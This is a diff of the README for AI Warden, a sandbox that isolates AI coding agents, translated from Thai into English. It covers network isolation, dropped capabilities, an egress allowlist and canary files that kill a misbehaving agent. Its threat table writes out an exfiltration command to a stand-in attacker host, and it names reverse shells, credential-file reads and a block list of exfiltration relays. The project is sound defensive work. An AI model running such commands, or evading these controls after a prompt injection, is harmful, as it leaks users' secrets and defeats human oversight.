@@ -1,45 +1,48 @@
 # AI Warden
 
-> **Zero-Trust OS-level isolation sandbox สำหรับ AI coding agent**
-> รัน Claude Code, Aider, Codex CLI, Hermes และ Cursor Dev Container ได้อย่างปลอดภัย
-> โดยที่ agent เข้าไม่ถึงเครื่องโฮสต์ ส่งข้อมูลออกนอกไม่ได้ และขยับด้านข้างไม่ได้
+> **A zero-trust, OS-level isolation sandbox for AI coding agents.**
+> Run Claude Code, Aider, Codex CLI and Cursor Dev Containers (Hermes via a build arg) so that the agent
+> cannot reach your host, cannot send data out, and cannot move sideways.
 
 [![CI](https://github.com/mntoyg/AI-Warden/actions/workflows/ci.yml/badge.svg)](https://github.com/mntoyg/AI-Warden/actions/workflows/ci.yml)
 [![License: MIT](https://img.shields.io/badge/License-MIT-green.svg)](LICENSE)
 ![Platform](https://img.shields.io/badge/platform-Docker%20%7C%20Linux%20%7C%20WSL2%20%7C%20macOS-blue)
 
-**[Demo 60 วินาที](#demo-60-วินาที) · [เริ่มใช้งาน](#เริ่มใช้งานใน-4-คำสั่ง) ·
-[พิสูจน์ว่าทำงานจริง](#พิสูจน์ว่ามันทำงานจริง) · [ข้อจำกัด](#ข้อจำกัดที่ต้องรู้-พูดตรง-ๆ) ·
+**English**
+
+**[60-second demo](#60-second-demo) · [Quick start](#quick-start) ·
+[Proof it works](#proof-it-works) · [Limitations](#limitations-read-this) ·
 [Threat model](docs/THREAT_MODEL.md)**
 
 ---
 
-## ปัญหาที่ AI Warden แก้
+## The problem
 
-AI coding agent สมัยนี้รันคำสั่ง shell เอง แก้ไฟล์เอง และต่อเน็ตเองได้ทั้งหมด
-ถ้า agent โดน prompt injection จากไฟล์ใน repo, จาก issue บน GitHub, หรือจาก dependency สักตัว
-สิ่งที่มันทำได้ทันทีคือ
+Today's AI coding agents run shell commands, edit files and open network connections on their own.
+If an agent is hit by prompt injection — from a file in your repo, a GitHub issue, or a dependency —
+this is what it can do immediately:
 
-| ภัยคุกคาม | ผลลัพธ์ถ้าไม่มี sandbox |
+| Threat | Result without a sandbox |
 |---|---|
-| อ่าน `~/.ssh/id_rsa`, `~/.aws/credentials` | คีย์โฮสต์รั่วทั้งเครื่อง |
-| `curl -X POST https://attacker.tld -d @secrets` | ข้อมูลออกนอกแบบเงียบ ๆ |
-| `sudo` / setuid escalation | ยึดเครื่องเป็น root |
-| เปิด reverse shell | ผู้โจมตีเข้ามาแบบ interactive |
-| `rm -rf` นอกโฟลเดอร์โปรเจกต์ | ข้อมูลนอกโปรเจกต์เสียหาย |
+| Read `~/.ssh/id_rsa`, `~/.aws/credentials` | Host keys leak |
+| `curl -X POST https://attacker.tld -d @secrets` | Silent data exfiltration |
+| `sudo` / setuid escalation | Root on your machine |
+| Open a reverse shell | Interactive attacker access |
+| `rm -rf` outside the project folder | Damage to data outside the project |
 
-AI Warden ปิดทั้ง 5 ทางนี้ที่ระดับ **OS / kernel** ไม่ใช่ระดับ prompt
-เพราะกฎที่เขียนใน prompt นั้น agent เลือกไม่ทำตามได้ แต่ capability ที่ถูก drop ไปแล้วนั้นเรียกคืนไม่ได้
+AI Warden closes all five at the **OS / kernel level**, not at the prompt level.
+A rule written in a prompt is something an agent can choose to ignore. A capability that has already
+been dropped cannot be taken back.
 
 ---
 
-## Demo 60 วินาที
+## 60-second demo
 
-ใน workspace มี honeypot credential ที่ไม่มีใครบอก agent ว่ามีอยู่
-สมมติว่า agent ถูกยึดแล้วไปอ่านมัน
+The workspace contains a honeypot credential that nobody tells the agent about.
+Assume the agent has been hijacked and reads it.
 
-output ข้างล่างนี้คัดลอกมาจาก run จริงครั้งเดียว (act 3 ของ `./scripts/demo.sh --auto`, v1.0.6)
-บน Docker Desktop (Windows) ไม่ได้เขียนขึ้นใหม่ — ตัดบางบรรทัดออก (`...`) แต่ไม่ได้แก้ข้อความ
+The output below is copied from one real run (act 3 of `./scripts/demo.sh --auto`, v1.0.6) on Docker
+Desktop (Windows). It is not rewritten — some lines are cut (`...`) but no text is edited.
 
 ```console
 $ ./scripts/warden-cli.sh run ./workspaces/demo bash -- -c \
@@ -63,7 +66,7 @@ $ ./scripts/warden-cli.sh run ./workspaces/demo bash -- -c \
   PASS exit code 99 - the sandbox was terminated by the canary tripwire
 ```
 
-ทั้งหมดนี้จบภายใน 1 วินาที และเหลือหลักฐานไว้บนโฮสต์ นอก container ที่ตายไปแล้ว
+All of that finishes in under one second, and the evidence is left on the host, outside the dead container:
 
 ```json
 {
@@ -89,13 +92,13 @@ $ ./scripts/warden-cli.sh run ./workspaces/demo bash -- -c \
 }
 ```
 
-(`mode: sentinel` = ใบรายงานนี้เขียนโดย monitor นอกกรง ไม่ใช่ตัวในกรงที่ agent
-เอื้อมถึงได้ sentinel ถือแค่ `CAP_KILL` จึงอ่าน `/proc/<pid>/fd` ไม่ได้ — และรายงาน**บอกเอง**
-ว่า `"attribution": "restricted"` แทนที่จะทำเหมือนเห็นครบ หลักฐาน fd เต็ม ๆ อยู่ในบรรทัด
-`suspect` ของ log ข้างบน ดู [`docs/THREAT_MODEL.md`](docs/THREAT_MODEL.md) §3.3 และ
-[`docs/DEMO.md`](docs/DEMO.md) §3)
+`mode: sentinel` means this report was written by a monitor **outside** the cage, not by the in-container
+one that the agent can reach. The sentinel holds only `CAP_KILL`, so it cannot read `/proc/<pid>/fd` — and the
+report **says so itself** (`"attribution": "restricted"`) instead of pretending to see everything. The full
+descriptor evidence is in the `suspect` line of the log above. See [`docs/THREAT_MODEL.md`](docs/THREAT_MODEL.md) §3.3
+and [`docs/DEMO.md`](docs/DEMO.md) §3.
 
-สิ่งที่เห็นในกรงเดียวกันนั้น — ยืนยันจากในตัว sandbox เอง ไม่ใช่จากคำโฆษณา
+What the same cage looks like from the inside — confirmed from within the sandbox, not from marketing:
 
 ```
 uid=1001(ai_user)  CapBnd: 0000000000000000  NoNewPrivs: 1
@@ -106,106 +109,107 @@ uid=1001(ai_user)  CapBnd: 0000000000000000  NoNewPrivs: 1
   PASS IP-literal destinations are refused too (no allowlist bypass by address)
 ```
 
-รันเองได้ทั้งชุดด้วยคำสั่งเดียว — สคริปต์นี้ **ตรวจข้ออ้างของตัวเองทุกข้อ**
-ถ้าอะไรไม่เกิดขึ้นจริงมันจะ FAIL ไม่ใช่เล่าต่อ
+You can run the whole thing yourself with one command. The script **checks every claim it makes** — if
+something did not really happen, it fails instead of narrating:
 
 ```bash
 ./scripts/demo.sh --auto
 ```
 
-ขั้นตอนเต็ม + สิ่งที่ควรพูดตอนสาธิตอยู่ใน [`docs/DEMO.md`](docs/DEMO.md)
+The full walkthrough and talking points are in [`docs/DEMO.md`](docs/DEMO.md).
 
 ---
 
-## สถาปัตยกรรม
+## Architecture
 
 ```
                               internet
                                   |
-                       [ warden_external ]  ← bridge ปกติ
+                       [ warden_external ]  <- ordinary bridge
                                   |
                     +---------------------------+
                     |   warden-egress-proxy     |  squid, DENY ALL by default
-                    |   allowlist เท่านั้น        |  ทุก request ถูก log ไว้
+                    |   allowlist only          |  every request is logged
                     +---------------------------+
                                   |
-                     [ warden_internal ]  ← internal: true → ไม่มี route ออกเน็ต
+                     [ warden_internal ]  <- internal: true -> no route to the internet
                                   |
         +-------------------------+-------------------------+
         |                                                   |
 +---------------------------+                 +---------------------------+
 |  warden-agent-sandbox     |                 |  warden-canary-sentinel   |
-|  uid 1001 (ai_user)       |   PID namespace |  CAP_KILL อย่างเดียว        |
-|  --cap-drop=ALL           |<--------------->|  ไม่มี network เลย          |
-|  no-new-privileges        |     ร่วมกัน      |  rootfs read-only          |
-|  mount แค่ /workspace     |                 |  ฆ่า agent เมื่อ canary ถูกแตะ |
-+---------------------------+                 +---------------------------+
+|  uid 1001 (ai_user)       |  shared PID ns  |  CAP_KILL only            |
+|  --cap-drop=ALL           |<--------------->|  no network at all        |
+|  no-new-privileges        |                 |  read-only rootfs         |
+|  mounts /workspace only   |                 |  kills the agent when a   |
++---------------------------+                 |  canary is touched        |
+                                              +---------------------------+
 ```
 
-**หัวใจของงานนี้อยู่ที่บรรทัดเดียวใน `docker-compose.yml`:**
+**The heart of it is one setting in `docker-compose.yml`:**
 
 ```yaml
 networks:
   warden_internal:
-    internal: true      # Docker ไม่ติดตั้ง gateway route ให้ network นี้
+    internal: true      # Docker installs no gateway route for this network
 ```
 
-เมื่อ network เป็น `internal` ตัว container ของ agent **เปิด socket ออกอินเทอร์เน็ตไม่ได้เลยในระดับ kernel**
-ไม่ใช่แค่ "ถูกบล็อกด้วย firewall rule" — มันไม่มีเส้นทางให้เดินตั้งแต่แรก
-ทางออกเดียวคือ proxy ซึ่งปฏิเสธทุกอย่างที่ไม่อยู่ใน allowlist
+On an `internal` network the agent container **cannot open a socket to the internet at the kernel level**.
+It is not "blocked by a firewall rule" — there is simply no route to walk. The only way out is the proxy,
+which refuses everything that is not on the allowlist.
 
 ---
 
-## เริ่มใช้งานใน 4 คำสั่ง
+## Quick start
 
-เปิด Docker ให้ขึ้นก่อน (`docker info` ต้องผ่าน) — `setup-host.sh` เป็น fail-closed
-ถ้า daemon ไม่ตอบมันจะขึ้น `[fail] docker daemon is not reachable` แล้วออกด้วย exit 1
+Docker must be running (`docker info` must succeed). `setup-host.sh` fails closed: if the daemon does not
+answer it prints `[fail] docker daemon is not reachable` and exits 1.
 
 ```bash
 git clone https://github.com/mntoyg/AI-Warden.git
 cd AI-Warden
-./scripts/setup-host.sh          # ตรวจ prerequisite, สร้าง .env (mode 600) และ network
+./scripts/setup-host.sh          # checks prerequisites, creates .env (mode 600) and the networks
 ```
 
 ```bash
-./scripts/warden-cli.sh build     # build image ทั้ง agent และ egress proxy (~3-4 GB ครั้งแรก)
+./scripts/warden-cli.sh build     # builds the agent and egress-proxy images (~3-4 GB the first time)
 ```
 
 ```bash
-./scripts/warden-cli.sh up        # เปิด egress filter + พิสูจน์ว่า audit trail มีชีวิต
+./scripts/warden-cli.sh up        # starts the egress filter and proves the audit trail is alive
 ```
 
 ```bash
-./scripts/verify-isolation.sh     # พิสูจน์ว่า isolation ใช้งานได้จริง (phase A-M, ~20 นาที)
+./scripts/verify-isolation.sh     # proves the isolation works (phases A-M, ~20 minutes)
 ```
 
-จากนั้นรัน agent:
+Then run an agent:
 
 ```bash
 ./scripts/warden-cli.sh run ./my-project claude
 ```
 
-ทุกคำสั่งมี alias ใน `Makefile` (`make build`, `make up`, `make run-claude WS=./my-project`,
-`make logs`) ถ้าเครื่องมี `make` — **บน Windows ไม่มี `make` ติดมาด้วย** จึงใช้ `./scripts/warden-cli.sh`
-เป็นชุดหลัก (เดินตามชุดนี้จาก clone สดแล้วใน session 16: `setup-host.sh` ผ่าน 12 ข้อ,
-build 8 วินาทีเมื่อ cache อยู่, `up` 5 วินาที, session แรก ~17 วินาที — ดู `docs/DEMO.md` §0)
+Every command also has a `Makefile` alias (`make build`, `make up`, `make run-claude WS=./my-project`,
+`make logs`) if `make` is installed — **Windows does not ship with `make`**, so `./scripts/warden-cli.sh` is the
+primary interface. (This path was walked from a fresh clone in session 16: `setup-host.sh` passed 12 checks,
+build took 8 s with a warm cache, `up` took 5 s, first session ~17 s — see `docs/DEMO.md` §0.)
 
 ---
 
-## ใส่ API key อย่างปลอดภัย
+## Handling API keys safely
 
 ```bash
 cp .env.example .env
 chmod 600 .env
 ```
 
-แก้ `.env` ใส่คีย์ที่ต้องใช้ แล้ว AI Warden จะส่งให้ container ตอน runtime เท่านั้น
+Put the keys you need in `.env`. AI Warden hands them to the container at runtime only.
 
-**key ไม่เคยถูก bake เข้า image ไม่เคยขึ้นใน `ps` และไม่เคยอยู่ใน shell history**
-เพราะ `warden-cli.sh` ส่งด้วย `docker run -e NAME` (ไม่มี `=value`)
-ซึ่ง docker client จะไปอ่านค่าจาก environment ของ shell ที่เรียกเอง — ค่าจริงไม่เคยผ่าน argv
+**A key is never baked into an image, never shown in `ps`, and never in your shell history.**
+`warden-cli.sh` passes it with `docker run -e NAME` (no `=value`), so the docker client reads the value from
+the environment of the calling shell — the real value never goes through argv.
 
-ถ้าชอบ export ใน shell ก็ได้เหมือนกัน:
+Exporting in your shell works too:
 
 ```bash
 export ANTHROPIC_API_KEY="sk-ant-..."
@@ -214,29 +218,29 @@ export ANTHROPIC_API_KEY="sk-ant-..."
 
 ---
 
-## คำสั่งทั้งหมด
+## Commands
 
-| คำสั่ง | ทำอะไร |
+| Command | What it does |
 |---|---|
-| `warden-cli.sh build` | build image agent + egress proxy |
-| `warden-cli.sh up` / `down` | เปิด / ปิด egress filter และ network |
-| `warden-cli.sh run <folder> [agent]` | รัน agent โดย mount แค่ `<folder>` |
-| `warden-cli.sh exec <container>` | เข้าไปใน sandbox ที่รันอยู่ |
-| `warden-cli.sh status` | ดูสถานะ proxy / sandbox / incident |
-| `warden-cli.sh logs proxy` | ดู audit trail ของ egress ทุก request |
-| `warden-cli.sh allowlist add <domain>` | เพิ่มโดเมนใน allowlist |
-| `warden-cli.sh verify` | รันชุดทดสอบ isolation ทั้งหมด |
-| `warden-cli.sh doctor` | ตรวจ prerequisite ของโฮสต์ |
+| `warden-cli.sh build` | Build the agent and egress-proxy images |
+| `warden-cli.sh up` / `down` | Start / stop the egress filter and networks |
+| `warden-cli.sh run <folder> [agent]` | Run an agent with only `<folder>` mounted |
+| `warden-cli.sh exec <container>` | Get a shell inside a running sandbox |
+| `warden-cli.sh status` | Show proxy / sandbox / incident state |
+| `warden-cli.sh logs proxy` | Show the egress audit trail (every request) |
+| `warden-cli.sh allowlist add <domain>` | Add a domain to the allowlist |
+| `warden-cli.sh verify` | Run the whole isolation suite |
+| `warden-cli.sh doctor` | Check the host's prerequisites |
+| `warden-cli.sh stop` | Stop sandboxes and clean up leftovers |
 
-`agent` ที่รองรับ: `claude` | `aider` | `codex` | `bash` — ติดตั้งมาให้ใน image แล้ว
-และ `aider-local` สำหรับโมเดลในเครื่อง (ดูหัวข้อถัดไป)
+Supported `agent` values: `claude` · `aider` · `codex` · `bash` — all installed in the image — plus
+`aider-local` for a model on your own machine (next section).
 
-`codex` ใช้ `OPENAI_API_KEY` จาก `.env` — launcher จะ login ให้จาก environment (ไม่ผ่าน argv)
-และเปิด codex ด้วย sandbox ของมันเองปิดอยู่ เพราะ sandbox นั้นทำงานใน container ที่ไม่มี
-capability ไม่ได้ ส่วนขอบเขตจริงคือ AI Warden ดูเหตุผลใน
-[`docs/THREAT_MODEL.md`](docs/THREAT_MODEL.md) §3.6
+`codex` uses `OPENAI_API_KEY` from `.env`: the launcher logs in from the environment (not through argv) and
+starts codex with its own sandbox turned **off**, because that sandbox cannot work inside a container with no
+capabilities. The real boundary is AI Warden — see [`docs/THREAT_MODEL.md`](docs/THREAT_MODEL.md) §3.6.
 
-ตัวอื่น (เช่น `hermes`) เพิ่มได้ตอน build แล้วเรียกชื่อได้เลย:
+Other agents (for example `hermes`) can be added at build time and then called by name:
 
 ```bash
 docker build -f core/Dockerfile \
@@ -245,94 +249,94 @@ docker build -f core/Dockerfile \
   -t ai-warden/agent:latest .
 ```
 
-ถ้าเรียก agent ที่ยังไม่ได้ติดตั้ง entrypoint จะบอกวิธีเพิ่มให้ ไม่ใช่แค่ `command not found`
+If you call an agent that is not installed, the entrypoint tells you how to add it instead of a bare
+`command not found`.
 
-ส่ง argument ต่อให้ agent ได้ด้วย `--`:
+Pass arguments through to the agent with `--`:
 
 ```bash
 ./scripts/warden-cli.sh run ./my-api aider -- --model sonnet --no-auto-commits
 ```
 
-### โมเดลของตัวเองในเครื่อง (offline)
+### Your own model, offline
 
-มีไฟล์ GGUF ของตัวเอง (เช่นเทรน LoRA บน Colab แล้ว export มา) พร้อม `manifest.json` ที่ระบุ
-`gguf_file` และ `gguf_sha256` — ให้ aider ใช้โมเดลนั้นแทน API ภายนอก:
+If you have your own GGUF file (for example a LoRA you trained on Colab and exported) plus a `manifest.json`
+that names `gguf_file` and `gguf_sha256`, you can have aider use that model instead of an external API:
 
 ```bash
 WARDEN_MODEL_MANIFEST=~/models/warden-coder-manifest.json \
   ./scripts/warden-cli.sh run ./my-project aider-local
 ```
 
-session แบบนี้ **offline ล้วน**: agent กับ llama.cpp server อยู่บน network `internal` ส่วนตัวของ
-session นั้น ไม่มี proxy ไม่มี route ออก โค้ดใน workspace จึงออกนอกเครื่องไม่ได้เชิงโครงสร้าง
-และไม่มี cloud API key หรือ `.env` ถูกส่งเข้าไปเลย (entrypoint ตรวจซ้ำเองว่า offline จริง
-ไม่งั้นไม่ยอมเริ่ม — exit 78)
+A session like this is **fully offline**: the agent and the llama.cpp server sit on a private `internal`
+network of that session, with no proxy and no route out. Code in the workspace therefore cannot leave the
+machine, structurally, and no cloud API key or `.env` is passed in at all (the entrypoint re-checks that it
+really is offline and refuses to start otherwise — exit 78).
 
-- ไฟล์ GGUF ต้องตรงกับ sha256 ใน manifest และ manifest ต้องอยู่ **นอก** workspace
-  (ถ้าอยู่ข้างใน agent แก้ได้ทั้งโมเดลและ hash) ไม่ผ่านข้อไหน = exit 78 ไม่มีอะไรถูกสร้าง
-- model server รันเป็น uid 65534, rootfs read-only, ไม่มี capability, ปิด web UI และ `/slots`,
-  image ถูก pin ด้วย digest; จบ session (0 / 78 / 99) แล้วถูกลบพร้อม network
-- ค่าเริ่มต้นใช้ CPU ปรับได้ด้วย `WARDEN_MODEL_CTX` (ค่าเริ่มต้น 8192) และ `WARDEN_MODEL_MEMORY`
-  (ค่าเริ่มต้น `4g`) ใส่ `WARDEN_MODEL_GPU=1` เพื่อรันโมเดลบน GPU (NVIDIA + Docker ที่ส่ง `--gpus` ได้):
-  GPU ถูกส่งให้ model server เท่านั้น ไม่ให้ agent และ CLI จะเช็คจาก log ของ server ว่า offload
-  **ครบทุก layer** — ไม่มี GPU หรือ offload ไม่ครบ = ปฏิเสธ ไม่ตกไป CPU เงียบ ๆ (THREAT_MODEL §3.7 M7)
-- pip / npm / git ใน session นี้ออกเน็ตไม่ได้ (ตั้งใจ) CLI ส่ง metadata ของโมเดล (context =
-  `WARDEN_MODEL_CTX`, ค่าใช้จ่าย 0) ให้ aider เอง aider จึงไม่ต้องไปดึงรายการโมเดลจาก GitHub ตอนเริ่ม
-- `warden-cli.sh status` แสดง model server ทุกตัว (cpu / GPU) และบอก `ORPHANED` ถ้า sandbox ของมันหายไป
-  แล้ว (เช่น CLI ถูก kill แรง ๆ จน trap ไม่ได้ทำงาน) — เก็บกวาดด้วย `warden-cli.sh stop`
-- `WARDEN_MODEL_MANIFEST` ไม่อ่านจาก `.env` โดยตั้งใจ: มันเปลี่ยนว่า session เป็นแบบไหน
-  จึงต้องสั่งเองทุกครั้ง (`WARDEN_MODEL_GPU` ก็เช่นกัน) ตรวจทั้งหมดนี้โดย phase I และ J ด้วยโมเดล
-  สาธารณะขนาด 1.2 MB
+- The GGUF must match the sha256 in the manifest, and the manifest must live **outside** the workspace
+  (inside it, the agent could edit both the model and its hash). Fail either check = exit 78, nothing is created.
+- The model server runs as uid 65534 with a read-only rootfs and no capabilities, with the web UI and `/slots`
+  disabled and its image pinned by digest. It is removed with its network when the session ends (0 / 78 / 99).
+- The default is CPU. Tune with `WARDEN_MODEL_CTX` (default 8192) and `WARDEN_MODEL_MEMORY` (default `4g`).
+  Set `WARDEN_MODEL_GPU=1` to run on a GPU (NVIDIA, Docker able to pass `--gpus`): the GPU goes to the model
+  server only, never to the agent, and the CLI checks the server log for **all layers** offloaded — no GPU or a
+  partial offload is refused, never silently downgraded to CPU (THREAT_MODEL §3.7 M7).
+- pip / npm / git cannot reach the network inside such a session (on purpose). The CLI passes the model's
+  metadata (context = `WARDEN_MODEL_CTX`, cost 0) to aider itself, so aider does not need to fetch a model
+  list from GitHub at start-up.
+- `warden-cli.sh status` lists every model server (cpu / GPU) and marks it `ORPHANED` if its sandbox is gone
+  (for example the CLI was killed hard and its trap never ran). Clean up with `warden-cli.sh stop`.
+- `WARDEN_MODEL_MANIFEST` is deliberately **not** read from `.env`: it changes what kind of session this is,
+  so you must set it on every run (same for `WARDEN_MODEL_GPU`). Phases I and J verify all of this with a public
+  1.2 MB model.
 
-วัดจริงบนเครื่องพัฒนา (Docker Desktop, RTX 3050 Laptop 4 GB) ด้วย Qwen2.5-Coder-1.5B-Instruct `q8_0`
-(1.89 GB) ที่ `WARDEN_MODEL_CTX=8192`:
+Measured on the developer machine (Docker Desktop, RTX 3050 Laptop 4 GB) with Qwen2.5-Coder-1.5B-Instruct
+`q8_0` (1.89 GB) at `WARDEN_MODEL_CTX=8192`:
 
-| | CPU (ค่าเริ่มต้น) | GPU (`WARDEN_MODEL_GPU=1`) |
+| | CPU (default) | GPU (`WARDEN_MODEL_GPU=1`) |
 |---|---|---|
-| โหลดโมเดลจนพร้อมตอบ | 35–65 s | ~33 s |
-| prompt processing | 41–83 tok/s | 3060 tok/s |
-| generation | 11–14 tok/s | 54–71 tok/s |
-| prompt 5.9k tokens | 90 s | 2 s |
-| memory | RAM สูงสุด 2.29 GB (ในเพดาน `4g`) | VRAM 1.95 / 4 GB, RAM 2.26 GB |
-| aider แก้บั๊กในไฟล์เดียว (669 tokens) | 11 s | 6 s |
+| Model load until ready | 35–65 s | ~33 s |
+| Prompt processing | 41–83 tok/s | 3060 tok/s |
+| Generation | 11–14 tok/s | 54–71 tok/s |
+| 5.9k-token prompt | 90 s | 2 s |
+| Memory | RAM peak 2.29 GB (under the `4g` cap) | VRAM 1.95 / 4 GB, RAM 2.26 GB |
+| aider fixes a bug in one file (669 tokens) | 11 s | 6 s |
 
 ---
 
-## สิ่งที่รับประกัน 5 ข้อ
+## The five guarantees
 
-### 1. Host Isolation — โฮสต์มองไม่เห็น
+### 1. Host isolation — the host is invisible
 
-mount เฉพาะโฟลเดอร์ที่ระบุไปที่ `/workspace` เท่านั้น
-`$HOME`, `~/.ssh`, `~/.aws`, `/etc` ของโฮสต์ และ Docker socket ไม่มีอยู่ในมุมมองของ container
+Only the folder you name is mounted, at `/workspace`. Your `$HOME`, `~/.ssh`, `~/.aws`, the host's `/etc` and
+the Docker socket do not exist from inside the container.
 
-`assert_safe_mount()` ใน `warden-cli.sh` จะปฏิเสธการ mount ที่อันตรายตั้งแต่ต้น:
-root ของ filesystem, ไดรฟ์ทั้งลูก, `$HOME` ทั้งก้อน, และตัว AI Warden เอง
-รวมถึง **volume ของสื่อถอดได้ทั้งลูก** — ชื่อพาธบอกไม่ได้ว่าอะไรคือ volume จึงถาม kernel: ถ้าพาธอยู่ใต้
-`/media`, `/run/media`, `/cygdrive` หรือ `/Volumes` **และเป็น mountpoint ของ filesystem ตัวเอง**
-มันคือทั้ง volume ไม่ใช่โปรเจกต์ (ครอบรูปแบบของ udisks ที่ลึกลงไปอีกชั้น เช่น `/media/<user>/<label>`)
-โฟลเดอร์โปรเจกต์ *ข้างใน* volume นั้นยัง mount ได้ตามปกติ (ตั้งแต่ v1.2.11, drill E3)
-ถ้าโฟลเดอร์ที่จะ mount มี `.ssh` / `.aws` / `.kube` / `.gnupg` อยู่ข้างใน มันจะถามยืนยันก่อน
+`assert_safe_mount()` in `warden-cli.sh` refuses dangerous mounts up front: the filesystem root, a whole
+drive, your whole `$HOME`, AI Warden itself, and **a whole removable volume**. A path name cannot tell you
+what is a volume, so the guard asks the kernel: a path under `/media`, `/run/media`, `/cygdrive` or `/Volumes`
+**that is the mountpoint of its own filesystem** is a whole volume, not a project (this covers udisks' deeper
+layout such as `/media/<user>/<label>`). A project folder *inside* such a volume still mounts normally
+(since v1.2.11, drill E3). If the folder contains `.ssh` / `.aws` / `.kube` / `.gnupg`, it asks you to confirm first.
 
-### 2. Privilege Containment — ไม่มีทางยกสิทธิ์
+### 2. Privilege containment — no way up
 
 ```
-uid 1001 (ai_user)   ·  password ถูก lock  ·  ไม่ได้ติดตั้ง sudo เลย
+uid 1001 (ai_user)   ·  password locked  ·  sudo is not installed at all
 --cap-drop=ALL       ·  CapBnd = 0000000000000000
---security-opt no-new-privileges  ·  setuid/setgid bit ถูกลบออกจาก image ทั้งหมด
+--security-opt no-new-privileges  ·  every setuid/setgid bit is stripped from the image
 ```
 
-การลบ setuid bit ทั้งอิมเมจ (`su`, `mount`, `chsh`, `newgrp`, `ping`) บวกกับ `no_new_privs`
-ทำให้ช่องทาง local privilege escalation หายไปทั้งหมด ไม่ใช่แค่ยากขึ้น
+Stripping the setuid bits from the whole image (`su`, `mount`, `chsh`, `newgrp`, `ping`) plus `no_new_privs`
+removes the local privilege-escalation paths entirely — not just makes them harder.
 
-> **หมายเหตุทางเทคนิค:** `CapEff` ของ process ที่ไม่ใช่ root จะเป็น 0 อยู่แล้ว
-> แม้ container จะยัง**ไม่ได้** drop capability เลยก็ตาม
-> AI Warden จึงตรวจ **`CapBnd`** (bounding set) ซึ่งเป็นค่าที่ `--cap-drop=ALL` เคลียร์จริง ๆ
-> ถ้าตรวจแค่ `CapEff` จะได้ผลลัพธ์ "ปลอดภัย" แบบหลอก ๆ
+> **Technical note:** a non-root process has `CapEff` = 0 even if the container has dropped *nothing*.
+> AI Warden therefore checks **`CapBnd`** (the bounding set), which is what `--cap-drop=ALL` actually clears.
+> Checking only `CapEff` would give a false "safe" answer.
 
-### 3. Egress Filtering — ออกได้เฉพาะที่อนุญาต
+### 3. Egress filtering — only what you allow
 
-policy เริ่มต้นคือ **DENY ALL** โดเมนที่อนุญาตอยู่ใน
-[`core/network/whitelist_domains.txt`](core/network/whitelist_domains.txt)
+The default policy is **DENY ALL**. Allowed domains live in
+[`core/network/whitelist_domains.txt`](core/network/whitelist_domains.txt):
 
 ```
 api.anthropic.com      api.openai.com        .perplexity.ai
@@ -340,42 +344,43 @@ github.com             .githubusercontent.com
 registry.npmjs.org     pypi.org              files.pythonhosted.org
 ```
 
-นอกจาก allowlist แล้ว proxy ยังบล็อกอีก 4 ชั้น เพื่อไม่ให้เลี่ยง allowlist ได้:
+Besides the allowlist, the proxy blocks four more ways around it:
 
-- **IP ตรง ๆ** — `https://1.1.1.1/` ถูกปฏิเสธ (`dstdom_regex` จับ IP literal ทั้ง v4/v6 และเลขฐานสิบล้วน)
-- **ปลายทาง private / link-local / metadata** — `169.254.169.254`, `10.0.0.0/8`, `metadata.google.internal` ปิดหมด กัน lateral movement และ cloud credential theft
-- **พอร์ตที่ไม่ใช่ 80/443** — `CONNECT github.com:22` ถูกปฏิเสธ ปิดทาง SSH tunnel
-- **relay ยอดนิยม** — `ngrok`, `webhook.site`, `pastebin`, `transfer.sh` ไม่อยู่ใน allowlist และ `allowlist add` ก็ปฏิเสธที่จะเพิ่มให้
+- **Raw IPs** — `https://1.1.1.1/` is refused (`dstdom_regex` catches IPv4/IPv6 literals and pure-decimal forms)
+- **Private / link-local / metadata destinations** — `169.254.169.254`, `10.0.0.0/8`, `metadata.google.internal`
+  are all closed, preventing lateral movement and cloud credential theft
+- **Ports other than 80/443** — `CONNECT github.com:22` is refused, closing the SSH tunnel
+- **Popular relays** — `ngrok`, `webhook.site`, `pastebin`, `transfer.sh` are not on the allowlist, and
+  `allowlist add` refuses to add them
 
-**AI Warden จงใจไม่ทำ SSL-bump** — ถ้า bump ต้องติดตั้ง CA ของ warden ลงใน sandbox
-และ proxy จะเห็น API key ของคุณเป็น cleartext ทุกตัว
-การกรองที่ระดับ CONNECT host บังคับได้ว่า "คุยกับใครได้บ้าง" โดยไม่ต้องรู้ว่า "คุยว่าอะไร"
+**AI Warden deliberately does not SSL-bump.** Bumping would require installing a warden CA in the sandbox, and
+the proxy would see every API key in cleartext. Filtering at the CONNECT host enforces *who the agent may talk
+to* without needing to know *what it says*.
 
-ทุก request ทั้งที่ผ่านและถูกปฏิเสธถูก log ไว้:
+Every request, allowed or refused, is logged:
 
 ```bash
 make logs
 ```
 
-### 4. Honeypot Canary — กับดักที่ฆ่า container ทันที
+### 4. Honeypot canary — a tripwire that kills the container
 
-ตอน container เริ่มทำงาน entrypoint จะวางไฟล์ล่อไว้:
+When the container starts, the entrypoint plants decoy files:
 
 ```
-/workspace/.secrets/credentials      <- named volume (ext4) บังคับใช้ได้ทุกแพลตฟอร์ม
-/workspace/.secrets/id_rsa           <- named volume (ext4) บังคับใช้ได้ทุกแพลตฟอร์ม
-/workspace/.secrets.canary           <- bind mount, ดูหัวข้อ "ข้อเท็จจริงเรื่องแพลตฟอร์ม"
+/workspace/.secrets/credentials      <- named volume (ext4): enforced on every platform
+/workspace/.secrets/id_rsa           <- named volume (ext4): enforced on every platform
+/workspace/.secrets.canary           <- bind mount, see "Platform facts" below
 /workspace/secrets.json              <- bind mount
 /workspace/.env.vault                <- bind mount
-/home/ai_user/.aws/credentials       <- overlayfs, บังคับใช้ได้เสมอ
-/home/ai_user/.ssh/id_rsa_backup     <- overlayfs, บังคับใช้ได้เสมอ
+/home/ai_user/.aws/credentials       <- overlayfs: always enforced
+/home/ai_user/.ssh/id_rsa_backup     <- overlayfs: always enforced
 ```
 
-ไฟล์เหล่านี้ถูกใส่ไว้เป็นบรรทัดแรกของ `.aiignore` และไฟล์ ignore ของทุกเครื่องมือ
-agent ที่ประพฤติดีจึงถูกบอกอย่างชัดเจนแล้วว่าอย่าแตะ
-**การเปิดอ่านไฟล์พวกนี้จึงไม่ใช่อุบัติเหตุ แต่เป็นหลักฐานของพฤติกรรมที่ผิด**
+They are listed first in `.aiignore` and in every tool's ignore file, so a well-behaved agent has been told
+explicitly not to touch them. **Opening one is therefore not an accident; it is evidence of misbehaviour.**
 
-เมื่อมีการ `open()` เกิดขึ้น:
+When an `open()` happens:
 
 ```
 [SECURITY BREACH] Canary file accessed by Agent Process!
@@ -384,19 +389,18 @@ agent ที่ประพฤติดีจึงถูกบอกอย่�
 [SECURITY BREACH] SIGKILL delivered to 3 process(es)
 ```
 
